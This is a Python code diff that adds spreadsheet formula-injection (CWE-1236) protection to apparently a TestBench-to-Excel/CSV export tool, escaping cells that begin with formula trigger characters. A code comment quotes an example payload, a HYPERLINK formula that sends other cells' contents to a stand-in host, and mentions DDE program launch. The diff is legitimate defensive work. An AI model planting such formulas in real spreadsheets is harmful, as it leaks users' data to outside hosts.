@@ -235,12 +235,15 @@ def _load_dataframe(
 
     date_format = to_python_datetime_format(config.simple_date_format)
     last_edited_idx = config.lastedit_column_no - 1
+    unescape = config.escape_formulas and file_path.suffix.lower() in _DELIMITED_SUFFIXES
     normalized_columns = [
         df.iloc[:, position].map(
             lambda value, keep_time=(position == last_edited_idx): (
                 _coerce_timestamp_cell(value, date_format)
                 if keep_time
-                else coerce_cell_to_string(value, date_format)
+                else coerce_cell_to_string(
+                    unescape_formula(value) if unescape else value, date_format
+                )
             )
         )
         for position in range(len(df.columns))
@@ -360,10 +363,54 @@ def _cell_value(
         return to_local_wall_time(value)
     if is_blank_cell(value):
         return ""
+    text = str(value)
     for udf in config.udfs:
         if udf.name == col_name and udf.type == ValueType.BOOLEAN:
-            return _map_boolean_write_value(value, *boolean_udf_labels(udf))
-    return str(value)
+            text = _map_boolean_write_value(value, *boolean_udf_labels(udf))
+            break
+    if as_text and config.escape_formulas:
+        return escape_formula(text)
+    return text
+
+
+# --- Formula injection (CWE-1236) ------------------------------------------------------------
+#
+# Every value comes from TestBench, where anyone who may file a defect can type it. Excel runs a
+# cell that starts with one of these characters as a formula: `=HYPERLINK("http://x/?"&B5)`
+# would send other cells away, and a CSV file may even start programs through DDE.
+
+_FORMULA_TRIGGERS = ("=", "+", "-", "@", "\t", "\r")
+_FORMULA_ESCAPE = "'"
+
+
+def _is_number(text: str) -> bool:
+    try:
+        float(text)
+    except ValueError:
+        return False
+    return True
+
+
+def escape_formula(text: str) -> str:
+    """Make *text* inert for a delimited file opened in Excel: prefix it with `'`.
+
+    A plain number such as `-5` is left alone; Excel reads it as a number, not a formula.
+    """
+    if text.startswith(_FORMULA_TRIGGERS) and not _is_number(text):
+        return _FORMULA_ESCAPE + text
+    return text
+
+
+def unescape_formula(value: Any) -> Any:
+    """Undo `escape_formula`, so a value read back is the one TestBench sent."""
+    if (
+        isinstance(value, str)
+        and value.startswith(_FORMULA_ESCAPE)
+        and value[1:].startswith(_FORMULA_TRIGGERS)
+        and not _is_number(value[1:])
+    ):
+        return value[1:]
+    return value
 
 
 def _map_boolean_write_value(value: Any, true_value: str, false_value: str) -> str:
@@ -438,6 +485,10 @@ def _write_row_to_excel(
                 cell.number_format = to_excel_number_format(config.simple_date_format)
             else:
                 cell.value = None if value == "" else value
+                if isinstance(value, str) and value:
+                    # openpyxl turns a string starting with `=` into a formula; a value from
+                    # TestBench is text, whatever it starts with.
+                    cell.data_type = "s"
         _save_workbook(workbook, defect_path)
     finally:
         workbook.close()
